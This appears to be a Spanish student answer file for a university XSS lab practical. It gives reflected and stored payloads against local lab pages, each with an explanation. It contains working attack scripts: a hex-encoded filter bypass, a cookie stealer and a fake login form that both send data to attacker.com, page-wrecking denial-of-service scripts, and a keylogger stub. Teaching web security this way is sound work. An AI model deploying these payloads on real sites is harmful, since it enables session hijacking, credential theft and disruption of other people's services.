@@ -1,0 +1,239 @@
+PRÁCTICA 04 - EXPLOTACIÓN DE VULNERABILIDADES: CROSS-SITE SCRIPTING (XSS)
+ARCHIVO DE RESPUESTAS Y SCRIPTS
+
+================================================================================
+EJERCICIO 1: Agregar mensaje "Esta página es vulnerable" en rojo cursivo
+================================================================================
+
+SCRIPT:
+<i style="color:red">Esta página es vulnerable</i>
+
+URL COMPLETA:
+http://localhost/Proyecto03/reflectedXxs.php?search=<i style="color:red">Esta página es vulnerable</i>
+
+EXPLICACIÓN:
+Este exploit utiliza XSS reflejado aprovechando que el parámetro 'search' se imprime directamente sin sanitización en la línea 35 del código PHP. Al inyectar HTML con estilos en línea, podemos controlar la apariencia del contenido mostrado. El navegador interpreta las etiquetas HTML inyectadas como parte legítima de la página.
+
+
+================================================================================
+EJERCICIO 2: Crear ventana de alerta con el mensaje "Estás siendo hackeado"
+================================================================================
+
+SCRIPT:
+<script>alert("Estás siendo hackeado");</script>
+
+URL COMPLETA:
+http://localhost/Proyecto03/reflectedXxs.php?search=<script>alert("Estás siendo hackeado");</script>
+
+EXPLICACIÓN:
+Este ataque XSS reflejado inyecta código JavaScript malicioso directamente en el parámetro de búsqueda. Cuando el servidor devuelve la respuesta con nuestro script sin filtrar, el navegador lo ejecuta mostrando una alerta. Este es un ejemplo clásico de XSS reflejado donde el código malicioso no se almacena pero se ejecuta inmediatamente.
+
+
+================================================================================
+EJERCICIO 3: Agregar marquee en rojo "Haz clic para ganar increíbles premios" con redirección a amazon.com
+================================================================================
+
+SCRIPT:
+<marquee style="color:red" onclick="window.location='https://amazon.com'">Haz clic para ganar increíbles premios</marquee>
+
+URL COMPLETA:
+http://localhost/Proyecto03/reflectedXxs.php?search=<marquee style="color:red" onclick="window.location='https://amazon.com'">Haz clic para ganar increíbles premios</marquee>
+
+EXPLICACIÓN:
+Este exploit combina manipulación HTML con eventos JavaScript. Usa la etiqueta <marquee> (texto en movimiento) para llamar la atención de la víctima. El evento onclick ejecuta JavaScript que redirige a amazon.com cuando el usuario hace clic. Este tipo de ataque simula técnicas de phishing donde se atrae a usuarios desprevenidos a sitios externos.
+
+
+================================================================================
+EJERCICIO 4: Texto parpadeante con fondo amarillo y letras rojas "Vulnerable a XSS. Cuidado!"
+================================================================================
+
+SCRIPT:
+<style>@keyframes blink{0%,50%{opacity:1}51%,100%{opacity:0}}</style><span style="background:yellow;color:red;animation:blink 1s infinite">Vulnerable a XSS. Cuidado!</span>
+
+URL COMPLETA:
+http://localhost/Proyecto03/reflectedXxs.php?search=<style>@keyframes blink{0%,50%{opacity:1}51%,100%{opacity:0}}</style><span style="background:yellow;color:red;animation:blink 1s infinite">Vulnerable a XSS. Cuidado!</span>
+
+EXPLICACIÓN:
+Este exploit inyecta tanto CSS como HTML. Define una animación CSS usando @keyframes que hace parpadear el texto alternando la opacidad. Luego aplica esta animación a un span con fondo amarillo y texto rojo. Demuestra que XSS no solo permite ejecutar JavaScript, sino también inyectar estilos arbitrarios que pueden modificar completamente la apariencia de la página.
+
+
+================================================================================
+EJERCICIO 5: Alerta codificada en hexadecimal con redirección a Wikipedia XSS
+================================================================================
+
+SCRIPT NORMAL:
+<script>alert("Redirigiendo a Wikipedia");window.location.href="https://es.wikipedia.org/wiki/Cross-site_scripting";</script>
+
+SCRIPT CODIFICADO EN HEXADECIMAL:
+%3C%73%63%72%69%70%74%3E%61%6C%65%72%74%28%22%52%65%64%69%72%69%67%69%65%6E%64%6F%20%61%20%57%69%6B%69%70%65%64%69%61%22%29%3B%77%69%6E%64%6F%77%2E%6C%6F%63%61%74%69%6F%6E%2E%68%72%65%66%3D%22%68%74%74%70%73%3A%2F%2F%65%73%2E%77%69%6B%69%70%65%64%69%61%2E%6F%72%67%2F%77%69%6B%69%2F%43%72%6F%73%73%2D%73%69%74%65%5F%73%63%72%69%70%74%69%6E%67%22%3B%3C%2F%73%63%72%69%70%74%3E
+
+URL COMPLETA:
+http://localhost/Proyecto03/reflectedXxs.php?search=%3C%73%63%72%69%70%74%3E%61%6C%65%72%74%28%22%52%65%64%69%72%69%67%69%65%6E%64%6F%20%61%20%57%69%6B%69%70%65%64%69%61%22%29%3B%77%69%6E%64%6F%77%2E%6C%6F%63%61%74%69%6F%6E%2E%68%72%65%66%3D%22%68%74%74%70%73%3A%2F%2F%65%73%2E%77%69%6B%69%70%65%64%69%61%2E%6F%72%67%2F%77%69%6B%69%2F%43%72%6F%73%73%2D%73%69%74%65%5F%73%63%72%69%70%74%69%6E%67%22%3B%3C%2F%73%63%72%69%70%74%3E
+
+EXPLICACIÓN:
+Este exploit demuestra técnicas de ofuscación para evadir filtros básicos. El código JavaScript se codifica en hexadecimal (URL encoding) antes de enviarse. Los navegadores decodifican automáticamente estos valores, por lo que el script se ejecuta normalmente. Esta técnica puede bypassear filtros simples que buscan palabras clave como "<script>" en texto plano. Muestra una alerta y luego redirige a la página de Wikipedia sobre XSS.
+
+TABLA DE CODIFICACIÓN:
+< = %3C
+> = %3E
+/ = %2F
+" = %22
+; = %3B
+. = %2E
+( = %28
+) = %29
+
+
+================================================================================
+EJERCICIO 6: Obtener cookies y almacenarlas en archivo (storeXss.php)
+================================================================================
+
+SCRIPT:
+<script>
+document.write('<img src="http://attacker.com/steal.php?cookie=' + document.cookie + '">');
+</script>
+
+ALTERNATIVA (para demostración local):
+<script>
+var xhr = new XMLHttpRequest();
+xhr.open('POST', 'save_cookie.php', true);
+xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+xhr.send('cookie=' + encodeURIComponent(document.cookie));
+alert('Cookie robada: ' + document.cookie);
+</script>
+
+FORMA SIMPLE (solo mostrar):
+<script>alert('Cookie: ' + document.cookie);</script>
+
+EXPLICACIÓN:
+Este ataque de XSS almacenado roba las cookies de sesión de todos los usuarios que visiten la página. Las cookies a menudo contienen tokens de autenticación que permiten al atacante suplantar la identidad del usuario. El script extrae document.cookie y lo envía a un servidor controlado por el atacante. En un escenario real, el atacante configuraría un servidor remoto para recibir y almacenar estas cookies. Este es uno de los ataques XSS más peligrosos ya que compromete la sesión del usuario.
+
+
+================================================================================
+EJERCICIO 7: Comentario con direccionamiento oculto a video de YouTube (storeXss.php)
+================================================================================
+
+SCRIPT:
+<a href="https://www.youtube.com/watch?v=dQw4w9WgXcQ" style="color:black;text-decoration:none;" onmouseover="window.location='https://www.youtube.com/watch?v=dQw4w9WgXcQ'">Ver contenido importante</a>
+
+ALTERNATIVA MÁS AGRESIVA:
+<img src="x" onerror="window.location='https://www.youtube.com/watch?v=dQw4w9WgXcQ'" style="display:none">
+
+SCRIPT EMBED:
+<iframe width="560" height="315" src="https://www.youtube.com/embed/dQw4w9WgXcQ?autoplay=1" style="display:none"></iframe>
+
+EXPLICACIÓN:
+Este exploit de XSS almacenado se guarda en la base de datos y se ejecuta cada vez que alguien ve los comentarios. La primera versión crea un enlace engañoso que redirige al pasar el mouse. La segunda versión es más agresiva: usa una imagen inválida cuyo evento onerror ejecuta la redirección automáticamente. La tercera versión incrusta un iframe oculto que reproduce el video automáticamente en segundo plano. Este tipo de ataque demuestra cómo XSS almacenado afecta a todos los visitantes de la página, no solo a uno específico.
+
+
+================================================================================
+EJERCICIO 8: Script almacenado que muestra alerta "has sido hackeado" (storeXss.php)
+================================================================================
+
+SCRIPT:
+<script>alert('¡Has sido hackeado!');</script>
+
+VERSIÓN CON MÁS IMPACTO:
+<script>
+setInterval(function(){
+  alert('¡Has sido hackeado! Esta página ya no es segura.');
+}, 3000);
+</script>
+
+VERSIÓN PERSISTENTE:
+<script>
+window.onload = function() {
+  alert('¡Has sido hackeado!');
+  document.body.innerHTML = '<h1 style="color:red;text-align:center;margin-top:50px;">SITIO HACKEADO</h1>';
+};
+</script>
+
+EXPLICACIÓN:
+Este es un ataque XSS almacenado clásico. El script se guarda en la base de datos a través del formulario de comentarios. Cada vez que la página carga los comentarios (línea 105 del código), el script se ejecuta para todos los visitantes. La primera versión muestra una simple alerta. La segunda usa setInterval para mostrar alertas repetidas cada 3 segundos, haciendo la página inutilizable. La tercera versión modifica completamente el DOM, reemplazando todo el contenido de la página. Este ataque demuestra la persistencia y el alcance del XSS almacenado.
+
+
+================================================================================
+EJERCICIO 9: Alterar la página para hacerla inaccesible (storeXss.php)
+================================================================================
+
+SCRIPT 1 (Redireccionamiento infinito):
+<script>
+while(true) {
+  window.location.href = window.location.href;
+}
+</script>
+
+SCRIPT 2 (Modificación DOM):
+<script>
+document.body.innerHTML = '';
+document.body.style.background = 'black';
+</script>
+
+SCRIPT 3 (Interferencia con formularios):
+<script>
+document.querySelectorAll('form').forEach(f => f.remove());
+document.querySelectorAll('input, textarea, button').forEach(e => e.disabled = true);
+</script>
+
+SCRIPT 4 (Ataque más sofisticado):
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+  // Eliminar todos los formularios
+  document.querySelectorAll('form').forEach(f => f.remove());
+  // Sobrescribir todo el contenido
+  document.body.innerHTML = '<div style="background:red;color:white;padding:50px;text-align:center;font-size:30px;">ACCESO DENEGADO<br>Esta página ha sido comprometida</div>';
+  // Prevenir navegación
+  window.onbeforeunload = function() { return false; };
+});
+</script>
+
+EXPLICACIÓN:
+Estos scripts demuestran cómo XSS puede realizar ataques de denegación de servicio (DoS) a nivel de aplicación. El primer script crea un bucle infinito de recargas. El segundo elimina todo el contenido visible. El tercero desactiva todos los formularios, haciendo imposible interactuar con la página o limpiar la base de datos. El cuarto es el más sofisticado: elimina formularios, sobrescribe el contenido y previene la navegación. Para recuperar el acceso, sería necesario limpiar la base de datos directamente desde MySQL usando el comando TRUNCATE TABLE comentarios.
+
+
+================================================================================
+PROPUESTA ADICIONAL 1: Keylogger JavaScript
+================================================================================
+
+SCRIPT:
+<script>
+var keys = [];
+document.onkeypress = function(e) {
+  keys.push(e.key);
+  if (keys.length > 20) {
+    // Enviar keys a servidor atacante
+    console.log('Teclas capturadas:', keys.join(''));
+    keys = [];
+  }
+};
+</script>
+
+EXPLICACIÓN:
+Este exploit instala un keylogger en el navegador que captura todas las teclas presionadas por el usuario. En un escenario real, estas teclas se enviarían a un servidor controlado por el atacante, permitiendo robar contraseñas, información personal, y cualquier dato que el usuario escriba. Este ataque es particularmente peligroso en formularios de login o de información sensible.
+
+
+================================================================================
+PROPUESTA ADICIONAL 2: Phishing con formulario falso
+================================================================================
+
+SCRIPT:
+<script>
+document.body.innerHTML = `
+<div style="max-width:400px;margin:50px auto;padding:20px;border:1px solid #ccc;border-radius:5px;box-shadow:0 2px 10px rgba(0,0,0,0.1);">
+  <h2 style="text-align:center;color:#0b7dda;">Sesión Expirada</h2>
+  <p>Por favor, ingrese nuevamente sus credenciales:</p>
+  <form onsubmit="fetch('http://attacker.com/steal.php?user='+document.getElementById('u').value+'&pass='+document.getElementById('p').value);alert('Credenciales verificadas');return false;">
+    <input type="text" id="u" placeholder="Usuario" style="width:100%;padding:10px;margin:10px 0;"><br>
+    <input type="password" id="p" placeholder="Contraseña" style="width:100%;padding:10px;margin:10px 0;"><br>
+    <button type="submit" style="width:100%;padding:10px;background:#0b7dda;color:white;border:none;cursor:pointer;">Iniciar Sesión</button>
+  </form>
+</div>`;
+</script>
+
+EXPLICACIÓN:
+Este ataque avanzado reemplaza completamente el contenido de la página con un formulario de login falso que parece legítimo. Cuando el usuario ingresa sus credenciales, estas se envían al servidor del atacante. El usuario ve un mensaje de "verificación exitosa" y no sospecha nada. Este es un ejemplo de phishing mediante XSS, una de las técnicas más efectivas para robar credenciales ya que el formulario falso aparece en el dominio legítimo del sitio.
+
+
+================================================================================
+FIN DEL ARCHIVO DE RESPUESTAS
+================================================================================
